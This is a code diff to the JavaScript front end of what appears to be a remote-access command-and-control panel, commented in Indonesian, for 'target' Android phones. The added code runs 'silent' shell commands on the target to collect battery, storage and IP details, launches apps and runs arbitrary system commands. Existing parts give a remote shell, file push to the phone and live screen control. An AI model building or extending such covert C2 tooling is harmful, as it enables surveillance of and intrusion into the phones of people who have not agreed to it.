@@ -104,6 +104,7 @@ async function loadDevices(showLoading = true) {
             const isOnline = device.status === 'online';
             const card = document.createElement('div');
             card.className = 'device-card';
+            
             card.innerHTML = `
                 <div class="device-avatar">${(device.device_name || '?').charAt(0).toUpperCase()}</div>
                 <div class="device-info">
@@ -111,14 +112,7 @@ async function loadDevices(showLoading = true) {
                     <div class="device-meta">
                         <span class="status-dot ${device.status}"></span>
                         <span style="color: ${isOnline ? 'var(--success)' : 'var(--danger)'}">${isOnline ? 'Online' : 'Offline'}</span>
-                        ${isOnline ? '• 24ms' : ''}
                     </div>
-                    ${isOnline ? `
-                    <div class="device-tags">
-                        <span class="tag"><span class="material-symbols-rounded" style="font-size:14px;">battery_full</span> 84%</span>
-                        <span class="tag"><span class="material-symbols-rounded" style="font-size:14px;">wifi</span> 6</span>
-                    </div>
-                    ` : ''}
                 </div>
                 <div class="card-actions">
                     <button class="btn-icon primary" data-action="view" title="Lihat" ${!isOnline ? 'disabled style="opacity:0.4"' : ''}>
@@ -134,10 +128,18 @@ async function loadDevices(showLoading = true) {
                 if(!isOnline) { toast('Perangkat target sedang offline.', 'error'); return; }
                 
                 document.getElementById('detail-name').textContent = device.device_name;
+                document.getElementById('detail-avatar').textContent = (device.device_name || '?').charAt(0).toUpperCase();
                 currentDeviceId = device.device_id;
                 currentSource = device.source || 'screen';
                 
                 document.getElementById('detail-sheet').classList.remove('hidden');
+                
+                // Reset stats dan ambil data nyata
+                document.getElementById('stat-bat').textContent = '...';
+                document.getElementById('stat-storage').textContent = '...';
+                document.getElementById('stat-ip').textContent = '...';
+                fetchDeviceStats(currentDeviceId);
+                
                 try { tg.HapticFeedback.impactOccurred('light'); } catch(e){}
             };
 
@@ -161,7 +163,122 @@ async function loadDevices(showLoading = true) {
 }
 
 // ==========================================
-// 3. FITUR MODAL & C2 (ADB SHELL / FILE)
+// 3. TELEMETRY (REAL ADB DATA)
+// ==========================================
+async function fetchDeviceStats(deviceId) {
+    // 1. Ambil Baterai
+    sendSilentCommand(deviceId, "get_battery").then(out => {
+        const match = out.match(/(\d+)%/);
+        if (match) {
+            document.getElementById('stat-bat').textContent = match[1] + '%';
+            const ico = document.getElementById('ico-bat');
+            if (parseInt(match[1]) < 20) {
+                ico.textContent = 'battery_alert';
+                ico.className = 'material-symbols-rounded t-icon text-danger';
+            } else {
+                ico.textContent = 'battery_full';
+                ico.className = 'material-symbols-rounded t-icon text-success';
+            }
+        }
+    });
+
+    // 2. Ambil Storage (Menggunakan perintah df)
+    sendSilentCommand(deviceId, "df -h /data | tail -1 | awk '{print $5}'").then(out => {
+        const cleanOut = out.trim();
+        if (cleanOut && cleanOut.includes('%')) {
+            document.getElementById('stat-storage').textContent = cleanOut;
+        } else {
+            document.getElementById('stat-storage').textContent = 'Error';
+        }
+    });
+
+    // 3. Ambil IP (Menggunakan perintah ip addr)
+    sendSilentCommand(deviceId, "ip route get 1.1.1.1 | awk '{print $7}'").then(out => {
+        const cleanOut = out.trim();
+        // Validasi apakah output berupa IP Address yang valid
+        if (cleanOut && cleanOut.split('.').length === 4) {
+            document.getElementById('stat-ip').textContent = cleanOut;
+        } else {
+            document.getElementById('stat-ip').textContent = 'No IP';
+        }
+    });
+}
+
+async function sendSilentCommand(deviceId, cmd) {
+    try {
+        await fetch(`${API_BASE}/api/terminal/send`, {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ device_id: deviceId, action: "shell", payload: { command: cmd } })
+        });
+        const res = await fetch(`${API_BASE}/api/terminal/result/${deviceId}?timeout=8`);
+        const data = await res.json();
+        if (data.status === 'success') return data.output;
+        return data.output || 'Error';
+    } catch (e) {
+        return 'Timeout';
+    }
+}
+
+// ==========================================
+// 4. QUICK ACTIONS (APPS & SYSTEM)
+// ==========================================
+async function launchApp(pkg) {
+    toast('Membuka aplikasi...', 'info');
+    logActivity('Buka Aplikasi', `Mencoba membuka ${pkg}`, 'primary');
+    await sendSilentCommand(currentDeviceId, `open ${pkg}`);
+    toast('Perintah dikirim ke target', 'success');
+}
+
+async function runSilentCommand(cmd) {
+    toast('Mengirim perintah sistem...', 'info');
+    logActivity('Kontrol Sistem', `Menjalankan: ${cmd}`, 'warning');
+    await sendSilentCommand(currentDeviceId, cmd);
+    toast('Sistem merespons', 'success');
+}
+
+// ==========================================
+// 5. ACTIVITY LOG SYSTEM
+// ==========================================
+function logActivity(title, desc, type = 'primary') {
+    let logs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
+    const time = new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
+    
+    logs.unshift({ title, desc, type, time });
+    if (logs.length > 30) logs = logs.slice(0, 30); // Max 30 logs
+    
+    localStorage.setItem('vynora_logs', JSON.stringify(logs));
+    renderLogs();
+}
+
+function renderLogs() {
+    const list = document.getElementById('activity-list');
+    const logs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
+    
+    if (logs.length === 0) {
+        list.innerHTML = `<div class="empty-state" style="text-align:center; padding: 20px; color: var(--text-muted);">Belum ada aktivitas.</div>`;
+        return;
+    }
+    
+    list.innerHTML = logs.map(log => `
+        <div class="activity-item">
+            <div class="act-icon ${log.type}"><span class="material-symbols-rounded">terminal</span></div>
+            <div class="act-info">
+                <h4>${escapeHtml(log.title)}</h4>
+                <p>${escapeHtml(log.desc)}</p>
+            </div>
+            <span class="act-time">${log.time}</span>
+        </div>
+    `).join('');
+}
+
+function clearLogs() {
+    localStorage.removeItem('vynora_logs');
+    renderLogs();
+    toast('Log dibersihkan', 'success');
+}
+
+// ==========================================
+// 6. FITUR MODAL & C2 (ADB SHELL / FILE)
 // ==========================================
 document.getElementById('btn-adb-shell').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
@@ -199,6 +316,8 @@ async function executeTerminal() {
     out.innerHTML += `<div class="term-line term-muted" id="loading-cmd">Mengeksekusi...</div>`;
     out.scrollTop = out.scrollHeight;
     input.value = '';
+
+    logActivity('ADB Terminal', cmd, 'primary');
 
     try {
         await fetch(`${API_BASE}/api/terminal/send`, {
@@ -284,6 +403,7 @@ window.handleFileUpload = function(event) {
         const base64Data = reader.result.split(',')[1];
         
         toast('Mengirim file ke HP target...', 'info');
+        logActivity('Transfer File', file.name, 'success');
         document.getElementById('transfer-modal').classList.add('hidden');
         
         try {
@@ -305,7 +425,7 @@ window.handleFileUpload = function(event) {
 };
 
 // ==========================================
-// 4. WEBRTC VIEWER LOGIC (KONTROL LAYAR)
+// 7. WEBRTC VIEWER LOGIC (KONTROL LAYAR)
 // ==========================================
 document.getElementById('btn-kontrol-layar').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
@@ -328,6 +448,8 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
     document.getElementById('viewer-title').textContent = name || 'Live Viewer';
     document.getElementById('viewer-view').classList.remove('hidden');
     document.getElementById('bottom-nav').classList.add('hidden');
+
+    logActivity('Live Viewer', `Memulai stream ${initialSource}`, 'success');
 
     const loader = document.getElementById('video-loader');
     loader.style.display = 'flex';
@@ -480,7 +602,10 @@ function stopViewing(silent = false) {
     // Sembunyikan floating terminal saat keluar viewer
     document.getElementById('floating-term').classList.add('hidden');
     
-    if (!silent) loadDevices(false);
+    if (!silent) {
+        logActivity('Live Viewer', 'Sesi dihentikan', 'danger');
+        loadDevices(false);
+    }
 }
 
 async function switchSource(mode) {
@@ -528,7 +653,7 @@ document.getElementById('btn-refresh-2').onclick = () => { loadDevices(); try { 
 document.getElementById('btn-pair-new').onclick = () => tg.close();
 
 // ==========================================
-// 5. FLOATING ADB TERMINAL LOGIC
+// 8. FLOATING ADB TERMINAL LOGIC
 // ==========================================
 const fabAdb = document.getElementById('btn-floating-adb');
 const floatingTerm = document.getElementById('floating-term');
@@ -562,6 +687,8 @@ async function executeFloatingTerminal() {
     ftOutput.innerHTML += `<div class="term-line term-muted" id="ft-loading">Mengeksekusi...</div>`;
     ftOutput.scrollTop = ftOutput.scrollHeight;
     ftInput.value = '';
+
+    logActivity('Floating Shell', cmd, 'primary');
 
     try {
         await fetch(`${API_BASE}/api/terminal/send`, {
@@ -609,9 +736,8 @@ ftInput.addEventListener('keypress', (e) => {
 });
 btnFtSend.onclick = executeFloatingTerminal;
 
-
 // ==========================================
-// 6. FITUR DRAG & DROP KOTAK TERMINAL (FIXED)
+// 9. FITUR DRAG & DROP KOTAK TERMINAL
 // ==========================================
 let isDragging = false;
 let startX = 0, startY = 0;
@@ -620,20 +746,15 @@ let initialTranslateX = 0, initialTranslateY = 0;
 
 const dragHandle = document.getElementById('ft-drag-handle');
 
-// Gunakan pointer events untuk mendukung mouse dan layar sentuh secara bersamaan
 dragHandle.addEventListener("pointerdown", dragStart, { passive: false });
 document.addEventListener("pointermove", drag, { passive: false });
 document.addEventListener("pointerup", dragEnd);
 
 function dragStart(e) {
-    // Jangan drag jika yang diklik adalah tombol close
     if (e.target.closest('#btn-close-ft')) return;
 
-    // Jika pertama kali digeser, konversi posisi CSS awal (left/bottom) ke style top/left absolut + transform
     if (floatingTerm.style.transform === "") {
         const rect = floatingTerm.getBoundingClientRect();
-        
-        // Paksa posisi awal ke kiri atas (0,0) agar perhitungan transform akurat
         floatingTerm.style.left = "0px";
         floatingTerm.style.top = "0px";
         floatingTerm.style.bottom = "auto";
@@ -643,7 +764,6 @@ function dragStart(e) {
         
         floatingTerm.style.transform = `translate3d(${initialTranslateX}px, ${initialTranslateY}px, 0)`;
     } else {
-        // Ambil nilai transform yang sudah ada
         const transformMatrix = new DOMMatrixReadOnly(window.getComputedStyle(floatingTerm).transform);
         initialTranslateX = transformMatrix.m41;
         initialTranslateY = transformMatrix.m42;
@@ -653,14 +773,13 @@ function dragStart(e) {
     startX = e.clientX;
     startY = e.clientY;
     
-    // Cegah teks terblokir / tergeser saat drag
     document.body.style.userSelect = 'none'; 
     dragHandle.setPointerCapture(e.pointerId);
 }
 
 function drag(e) {
     if (!isDragging) return;
-    e.preventDefault(); // Cegah layar ikut ter-scroll saat kotak digeser
+    e.preventDefault();
 
     const dx = e.clientX - startX;
     const dy = e.clientY - startY;
@@ -668,7 +787,6 @@ function drag(e) {
     let newX = initialTranslateX + dx;
     let newY = initialTranslateY + dy;
 
-    // Batasi agar kotak tidak bisa keluar dari layar
     const maxX = window.innerWidth - floatingTerm.offsetWidth - 10;
     const maxY = window.innerHeight - floatingTerm.offsetHeight - 10;
     
@@ -688,6 +806,10 @@ function dragEnd(e) {
     }
 }
 
+// ==========================================
+// 10. INITIALIZATION
+// ==========================================
+renderLogs();
 loadDevices();
 setInterval(() => {
     const viewerHidden = document.getElementById('viewer-view').classList.contains('hidden');
